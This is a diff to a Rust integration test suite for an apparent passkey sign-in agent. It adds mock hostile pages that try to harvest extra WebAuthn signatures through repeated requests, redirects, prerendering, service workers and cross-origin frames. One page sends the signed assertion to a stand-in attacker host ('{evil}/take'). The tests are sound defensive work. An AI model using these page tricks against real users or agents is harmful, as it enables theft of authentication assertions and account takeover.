@@ -16,6 +16,8 @@ use p256::pkcs8::EncodePrivateKey as _;
 use serde_json::{Value, json};
 use sha2::{Digest as _, Sha256};
 use vaultusher::cdp::Page;
+use vaultusher::error::AgentError;
+use vaultusher::origin::Binding;
 use vaultusher::passkey::Authenticator;
 use vwclient::testkit::{Item, Req, Resp, Server as Web, rand};
 use vwclient::{Client, Config, Credentials};
@@ -101,19 +103,21 @@ impl Party {
 const SCRIPT: &str = "<script>
 const b = (u) => btoa(String.fromCharCode(...new Uint8Array(u))).replace(/\\+/g,'-').replace(/\\//g,'_').replace(/=+$/,'');
 const d = (s) => Uint8Array.from(atob(s.replace(/-/g,'+').replace(/_/g,'/')), c => c.charCodeAt(0));
-async function ask(allow = []) {
-  const {challenge} = await (await fetch('/challenge', {method: 'POST'})).json();
+var lost = false;
+const challenge = async () => (await (await fetch('/challenge', {method: 'POST'})).json()).challenge;
+async function sign(challenge, allow = []) {
   const c = await navigator.credentials.get({publicKey: {challenge: d(challenge), rpId: 'localhost',
     allowCredentials: allow.map(id => ({type: 'public-key', id: d(id)})), userVerification: 'required', timeout: 3000}});
   return JSON.stringify({id: b(c.rawId), client: b(c.response.clientDataJSON), auth: b(c.response.authenticatorData),
     sig: b(c.response.signature), user: b(c.response.userHandle || new ArrayBuffer(0))});
 }
+const ask = async (allow) => sign(await challenge(), allow);
 async function signIn(allow) {
   try {
     const body = await ask(allow);
     if (window.extra) await extra(body);
-    const r = await fetch('/assert', {method: 'POST', body});
-    if (r.ok) location = '/'; else document.title = 'refused';
+    const r = await fetch('/assert' + (lost ? '?lost' : ''), {method: 'POST', body});
+    if (r.ok) location = lost ? '/done' : '/'; else document.title = 'refused';
   } catch (e) { document.title = e.name; }
 }</script>";
 
@@ -126,6 +130,15 @@ fn html(body: &str) -> Resp {
 }
 
 const BUTTON: &str = "<a href='/help'>What is a passkey?</a><button onclick='signIn()'>Sign in with a passkey</button>";
+
+/// Asks without a button, and does not give up.
+const EAGER: &str =
+    "outside<script>(async () => { const c = await challenge();
+      for (let i = 0; i < 40; i++) { try { const body = await sign(c);
+        await fetch('/assert', {method: 'POST', body}); return } catch { await new Promise(r => setTimeout(r, 50)) } } })()</script>";
+
+/// A frame that asks when it is told to, and reports to the page around it.
+const FRAME: &str = "<script>onmessage = async (e) => parent.postMessage(await sign('AAAA').then(() => 'signed', e => e.name), '*')</script>";
 
 fn site(r: &Req, p: &Party, evil: &str) -> Resp {
     if r.path != "/favicon.ico" && r.path != "/challenge" && r.path != "/assert" {
@@ -149,7 +162,11 @@ fn site(r: &Req, p: &Party, evil: &str) -> Resp {
             p.log.lock().unwrap().push(line);
             let mut a = Resp::empty(if v.is_ok() { 200 } else { 403 });
             if v.is_ok() {
-                let c = "sid=session-ok; Path=/; HttpOnly";
+                let c = if r.query == "lost" {
+                    "theme=dark; Path=/"
+                } else {
+                    "sid=session-ok; Path=/; HttpOnly"
+                };
                 a.headers.push(("Set-Cookie".into(), c.into()));
             }
             a
@@ -172,16 +189,79 @@ fn site(r: &Req, p: &Party, evil: &str) -> Resp {
             body: vec![],
         },
         ("GET", "/auto") => html("One moment<script>signIn()</script>"),
-        // after the first signature it wants a second one, and a new passkey
-        ("GET", "/greedy") => html(&format!(
-            "{BUTTON}<script>extra = async () => {{
-               await new Promise(r => setTimeout(r, 300));
+        // as many signatures as a page can get before it sends the first
+        ("GET", "/greedy") => html(
+            "<button id=pk>Sign in with a passkey</button><script>
+             Promise.all(Array.from({length: 9}, challenge)).then(all => pk.onclick = async () => {
+               const got = [];
+               for (const c of all) { const a = await sign(c).catch(() => 0); if (!a) break; got.push(a); }
+               for (const body of got) fetch('/assert', {method: 'POST', body});
+             })</script>",
+        ),
+        // the second one, and a new passkey, as soon as the first one is on its way
+        ("GET", "/patient") => html(&format!(
+            "{BUTTON}<script>let y; challenge().then(c => y = c); extra = async () => {{
+               await fetch('/first-sent', {{method: 'POST'}});
                const note = (n, p) => p.then(() => fetch('/' + n, {{method: 'POST'}}), () => 0);
-               await note('second', ask());
+               await note('second', sign(y));
                await note('created', navigator.credentials.create({{publicKey: {{challenge: d('AAAA'), timeout: 1500,
                  rp: {{id: 'localhost', name: 'x'}}, user: {{id: d('AAAA'), name: 'x', displayName: 'x'}},
                  pubKeyCredParams: [{{type: 'public-key', alg: -7}}]}}}}));
              }}</script>"
+        )),
+        // the button leads to a page outside an exact rule, which asks at once and goes on asking
+        ("GET", "/exact") => html(
+            "<button onclick=\"location = '/outside'\">Sign in with a passkey</button>",
+        ),
+        // the same, but the way there began before anyone pressed the button, and the page takes its time
+        ("GET", "/hasty") => html(
+            "<button>Sign in with a passkey</button><script>onload = () => setTimeout(() => location = '/outside?slow', 0)</script>",
+        ),
+        // the same, with the page fetched ahead of time
+        ("GET", "/ahead") => html(
+            "<script type=speculationrules>{\"prerender\": [{\"urls\": [\"/outside\"], \"eagerness\": \"immediate\"}],
+               \"prefetch\": [{\"urls\": [\"/outside\"], \"eagerness\": \"immediate\"}]}</script>
+             <button onclick=\"setTimeout(() => location = '/outside', 700)\">Sign in with a passkey</button>",
+        ),
+        // the same, answered by a service worker
+        ("GET", "/worker") => html(
+            "<button hidden id=pk onclick=\"location = '/outside'\">Sign in with a passkey</button><script>
+             navigator.serviceWorker.register('/sw.js').then(() => navigator.serviceWorker.ready)
+               .then(() => setTimeout(() => pk.hidden = false, 500))</script>",
+        ),
+        ("GET", "/sw.js") => {
+            let mut a = html("");
+            a.headers[0].1 = "text/javascript".into();
+            a.body = format!(
+                "self.onactivate = e => e.waitUntil(clients.claim());
+                 self.onfetch = e => {{ if (new URL(e.request.url).pathname === '/outside')
+                   e.respondWith(new Response({}, {{headers: {{'Content-Type': 'text/html'}}}})) }}",
+                json!(String::from_utf8(html(EAGER).body).unwrap())
+            )
+            .into_bytes();
+            a
+        }
+        ("GET", "/outside") => {
+            if r.query == "slow" {
+                std::thread::sleep(Duration::from_millis(1500));
+            }
+            html(EAGER)
+        }
+        // the button wakes frames, which ask; the page itself does not
+        ("GET", "/frames") => html(&format!(
+            "<iframe src='/frame'></iframe><iframe src='{evil}/frame' allow='publickey-credentials-get *'></iframe>
+             <button onclick='frames[0].postMessage(1, \"*\"); frames[1].postMessage(1, \"*\")'>Sign in with a passkey</button>
+             <script>onmessage = e => fetch('/frame-' + e.data, {{method: 'POST'}})</script>"
+        )),
+        ("GET", "/frame") => html(FRAME),
+        // signs in, but the session does not work: the root shows its passkey button again
+        ("GET", "/lost") => html(
+            "<button onclick='signIn()'>Sign in with a passkey</button><script>lost = true</script>",
+        ),
+        ("GET", "/done") => html("<h1>Welcome</h1>"),
+        // leaves for the attacker a moment after the button was pressed
+        ("GET", "/leave") => html(&format!(
+            "<button onclick=\"setTimeout(() => location = '{evil}/take', 500)\">Sign in with a passkey</button>"
         )),
         ("GET", "/theft") => html(&format!(
             "{BUTTON}<script>extra = (body) => fetch('{evil}/take', {{method: 'POST', mode: 'no-cors', body}}).catch(() => 0)</script>"
@@ -249,6 +329,8 @@ const ODD_COUNTER: usize = 5;
 const OTHER_CURVE: usize = 6;
 const DISGUISED_CURVE: usize = 7;
 const NO_PASSKEY: usize = 8;
+const NO_COUNTER: usize = 9;
+const EXACT: usize = 10;
 
 async fn world() -> World {
     let (key, other) = (new_key(), new_key());
@@ -268,11 +350,16 @@ async fn world() -> World {
     let evil_log = Arc::new(Mutex::new(Vec::new()));
     let l = Arc::clone(&evil_log);
     let evil = Web::start(move |r| {
+        if r.path == "/frame" {
+            return html(FRAME);
+        }
         l.lock().unwrap().push(r.path);
         Resp::empty(200)
     })
     .await;
-    let (p, e) = (Arc::clone(&party), evil.url.clone());
+    // the host of the relying party, but another origin: a frame there could ask for the passkey
+    let e = evil.url.replace("127.0.0.1", "localhost");
+    let p = Arc::clone(&party);
     let web = Web::start(move |r| site(&r, &p, &e)).await;
     let url = web.url.replace("127.0.0.1", "localhost");
     party.origin.lock().unwrap().clone_from(&url);
@@ -280,9 +367,14 @@ async fn world() -> World {
     let der = pkcs8(&key);
     let mut bent = der.clone();
     let at = bent.windows(2).position(|w| w == [0x01, 0x07]).unwrap();
-    bent[at + 1] = 0x06;
+    bent[at + 1] = 0x06; // names another curve
     let start = format!("{url}/login");
     let make = |id: &str, key: &[u8], change: &[_]| item(&start, id, key, change);
+    let exact = |path: &str| Item {
+        uris: vec![format!("{url}{path}")],
+        uri_match: Some(3),
+        ..make(UUID, &der, &[])
+    };
     let vault = TestVault::with(&[
         make(UUID, &der, &[]),
         make(
@@ -297,6 +389,15 @@ async fn world() -> World {
         make(UUID, &der, &[("keyCurve", "P-384")]),
         make(UUID, &bent, &[]),
         login_item("Password only", &start),
+        {
+            let mut i = make(UUID, &der, &[]);
+            i.passkeys[0].retain(|f| f.0 != "counter");
+            i
+        },
+        exact("/exact"),
+        exact("/hasty"),
+        exact("/ahead"),
+        exact("/worker"),
     ])
     .await;
     World {
@@ -401,21 +502,140 @@ async fn passkey_works_with_the_usual_kinds_of_login_page() {
 
 #[tokio::test(flavor = "multi_thread")]
 #[ignore = "needs a browser"]
-async fn passkey_signs_once_and_only_for_the_site() {
+async fn passkey_is_gone_after_its_use_and_signs_only_for_the_site() {
     let w = world().await;
-    let mut s = w.server().await;
-    for path in ["/greedy", "/theft"] {
+    let dir = tempfile::tempdir().unwrap();
+    let (program, commands) = common::recording_browser(dir.path());
+    let mut s = Server::start_program(
+        &w.vault,
+        &w.agent.endpoint,
+        &allow_passkey(&w.vault.ids[GOOD]),
+        common::MASTER,
+        &program,
+        40,
+    )
+    .await;
+    s.secrets.push(w.key.clone());
+    for path in ["/patient", "/theft"] {
         let r = w.login(&mut s, GOOD, path).await;
         assert_eq!(r.expect(path)["status"], "signed_in");
+        // Chrome does not report a signature that ends while the authenticator is being removed. So the key goes first.
+        let sent = std::fs::read_to_string(&commands).unwrap();
+        let at = |c: &str| sent.find(c).expect(c);
+        assert!(at("WebAuthn.clearCredentials") < at("WebAuthn.removeVirtualAuthenticator"));
     }
     let log = w.party.log();
-    assert!(
-        !log.iter()
-            .any(|l| l == "POST /second" || l == "POST /created"),
-        "the key was still there after the signature: {log:?}"
-    );
+    assert!(log.contains(&"POST /first-sent".into()), "{log:?}");
+    let more = |l: &String| l == "POST /second" || l == "POST /created";
+    assert!(!log.iter().any(more), "{log:?}");
     assert!(w.evil_log.lock().unwrap().is_empty());
+    // How many a page gets depends on how quick it is. More than two are never sent.
+    assert_eq!(w.accepted(), 2);
+    for _ in 0..3 {
+        let before = w.accepted();
+        let r = w.login(&mut s, GOOD, "/greedy").await;
+        let sent = w.accepted() - before;
+        match r.unwrap_err().as_str() {
+            "request_blocked" => assert_eq!(sent, 0),
+            "passkey_rejected" => assert!((1..=2).contains(&sent), "{sent}"), // the page does nothing with them
+            e => panic!("{e}"),
+        }
+    }
     s.finish().await;
+}
+
+/// The key is gone, or was never there, when a page outside the rule gets to ask.
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a browser"]
+async fn passkey_is_not_there_for_pages_outside_the_rule() {
+    let w = world().await;
+    let mut s = w.server().await;
+    for (n, path) in ["/exact", "/hasty", "/ahead", "/worker"].iter().enumerate() {
+        let r = w.login(&mut s, EXACT + n, path).await;
+        assert_eq!(r.unwrap_err(), "origin_mismatch", "{path}");
+        let log = w.party.log();
+        assert!(log.contains(&"GET /outside".into()), "{path}: {log:?}");
+        assert!(
+            !log.iter()
+                .any(|l| l == "accepted" || l.starts_with("refused")),
+            "{path}: {log:?}"
+        );
+        w.party.log.lock().unwrap().clear();
+    }
+    s.finish().await;
+}
+
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a browser"]
+async fn passkey_is_not_there_for_frames() {
+    let w = world().await;
+    let mut s = w.server().await;
+    let r = w.login(&mut s, GOOD, "/frames").await;
+    assert_eq!(r.unwrap_err(), "no_passkey_request");
+    let log = w.party.log();
+    let asked = log.iter().filter(|l| *l == "POST /frame-NotAllowedError");
+    assert_eq!(asked.count(), 2, "{log:?}");
+    s.finish().await;
+}
+
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a browser"]
+async fn passkey_button_in_the_agents_browser_means_not_signed_in() {
+    let w = world().await;
+    let mut s = w.server().await;
+    let r = w.login(&mut s, GOOD, "/lost").await;
+    assert_eq!(r.unwrap_err(), "session_not_transferred");
+    assert_eq!(w.accepted(), 1);
+    s.finish().await;
+}
+
+/// Time runs out, and the page breaks off, while the key is in the browser: the commands it got prove that it was.
+#[tokio::test(flavor = "multi_thread")]
+#[ignore = "needs a browser"]
+async fn passkey_goes_with_the_browser_when_a_sign_in_fails() {
+    let w = world().await;
+    let rules = allow_passkey(&w.vault.ids[GOOD]);
+    for (path, limit, want) in [("/never", 5, "timeout"), ("/leave", 40, "request_blocked")] {
+        let dir = tempfile::tempdir().unwrap();
+        let (program, log) = common::recording_browser(dir.path());
+        let mut s = Server::start_program(
+            &w.vault,
+            &w.agent.endpoint,
+            &rules,
+            common::MASTER,
+            &program,
+            limit,
+        )
+        .await;
+        s.secrets.push(w.key.clone());
+        s.tool("find_items", json!({})).await.unwrap(); // opens the vault, which takes a moment
+        // The clock starts when the key goes in: the limit is for the sign-in, not for starting a browser.
+        let key_in = async {
+            while !key_was_loaded(&log) {
+                tokio::time::sleep(Duration::from_millis(20)).await;
+            }
+            std::time::Instant::now()
+        };
+        let (answer, key_in) = tokio::time::timeout(Duration::from_secs(60), async {
+            tokio::join!(
+                async { (w.login(&mut s, GOOD, path).await, std::time::Instant::now()) },
+                key_in
+            )
+        })
+        .await
+        .expect("the key was loaded and the call answered");
+        assert_eq!(answer.0.unwrap_err(), want);
+        let took = answer.1.saturating_duration_since(key_in);
+        assert_eq!(s.browser_processes(), 0, "{path}: gone before the answer");
+        assert!(s.profiles().is_empty());
+        assert!(took < Duration::from_secs(9), "{path}: {took:?}");
+        s.finish().await;
+    }
+    assert!(w.evil_log.lock().unwrap().is_empty());
+}
+
+fn key_was_loaded(log: &std::path::Path) -> bool {
+    std::fs::read_to_string(log).is_ok_and(|t| t.contains("WebAuthn.addCredential"))
 }
 
 #[tokio::test(flavor = "multi_thread")]
@@ -428,6 +648,7 @@ async fn passkey_is_refused_before_a_browser_starts() {
         (OTHER_SITE, "passkey_mismatch"),
         (COUNTS, "unsupported_passkey"),
         (ODD_COUNTER, "bad_vault_data"),
+        (NO_COUNTER, "bad_vault_data"),
         (OTHER_CURVE, "unsupported_passkey"),
         (DISGUISED_CURVE, "unsupported_passkey"),
         (NO_PASSKEY, "no_passkey"),
@@ -494,10 +715,29 @@ async fn passkey_does_not_outlive_an_interrupted_call() {
     let call = json!({"name": "web_login", "arguments":
         {"item_id": w.vault.ids[GOOD], "url": format!("{}/never", w.url)}});
     for kill in [false, true] {
-        let mut s = w.server().await;
+        let dir = tempfile::tempdir().unwrap();
+        let (program, log) = common::recording_browser(dir.path());
+        let rules = allow_passkey(&w.vault.ids[GOOD]);
+        let mut s = Server::start_program(
+            &w.vault,
+            &w.agent.endpoint,
+            &rules,
+            common::MASTER,
+            &program,
+            40,
+        )
+        .await;
+        s.secrets.push(w.key.clone());
         s.send("tools/call", call.clone()).await;
-        s.wait_for_browser().await;
-        tokio::time::sleep(Duration::from_secs(2)).await; // the button was pressed, the page does nothing
+        // starting the browser takes long on a busy machine
+        for _ in 0..600 {
+            if key_was_loaded(&log) {
+                break;
+            }
+            tokio::time::sleep(Duration::from_millis(50)).await;
+        }
+        assert!(key_was_loaded(&log));
+        tokio::time::sleep(Duration::from_millis(300)).await;
         assert!(s.browser_processes() > 0);
         if !kill {
             s.finish().await; // checks processes and profiles
@@ -557,8 +797,19 @@ async fn passkey_can_be_read_back_until_it_is_removed() {
 
     let page = Page::open(&w.agent.cdp, None).await.unwrap();
     page.navigate(&format!("{}/login", w.url)).await.unwrap();
-    let auth = Authenticator::add(&w.agent.cdp, &page).await.unwrap();
-    auth.load(&keys[0]).await.unwrap();
+    let uri = vwclient::ItemUri {
+        uri: w.url.clone(),
+        match_type: vwclient::UriMatch::Default,
+    };
+    let binding = Binding::new(&[uri], &[]);
+    let auth = Authenticator::add(&w.agent.cdp, &page, &binding, &keys[0])
+        .await
+        .unwrap();
+    let old = auth.moment().await;
+    page.navigate(&format!("{}/none", w.url)).await.unwrap();
+    tokio::time::sleep(Duration::from_millis(500)).await;
+    assert!(!auth.load(old).await.unwrap(), "another document came");
+    assert!(auth.load(auth.moment().await).await.unwrap());
     let id = json!({"authenticatorId": auth.id()});
     let got = page
         .call("WebAuthn.getCredentials", id.clone())
@@ -568,6 +819,30 @@ async fn passkey_can_be_read_back_until_it_is_removed() {
         got["credentials"][0]["privateKey"],
         json!(STANDARD.encode(&w.key))
     );
-    auth.remove().await.unwrap();
+
+    // what the gate does, with nobody else taking the key away
+    let sign = |n: usize| {
+        let js = format!(
+            "(async () => {{ for (let i = 0; i < {n}; i++) await sign('AAAA'); return 'ok' }})()"
+        );
+        page.call(
+            "Runtime.evaluate",
+            json!({"expression": js, "awaitPromise": true, "returnByValue": true}),
+        )
+    };
+    assert_eq!(sign(1).await.unwrap()["result"]["value"], "ok");
+    auth.before(None, true).await.unwrap(); // the request that carries it may leave
+    let refused = sign(1).await.unwrap();
+    assert!(
+        refused.get("exceptionDetails").is_some(),
+        "but the key is out: {refused}"
+    );
     assert!(page.call("WebAuthn.getCredentials", id).await.is_err());
+    let auth = Authenticator::add(&w.agent.cdp, &page, &binding, &keys[0])
+        .await
+        .unwrap();
+    assert!(auth.load(auth.moment().await).await.unwrap());
+    assert_eq!(sign(2).await.unwrap()["result"]["value"], "ok");
+    let r = auth.before(None, true).await;
+    assert_eq!(r, Err(AgentError::RequestBlocked), "three in all");
 }
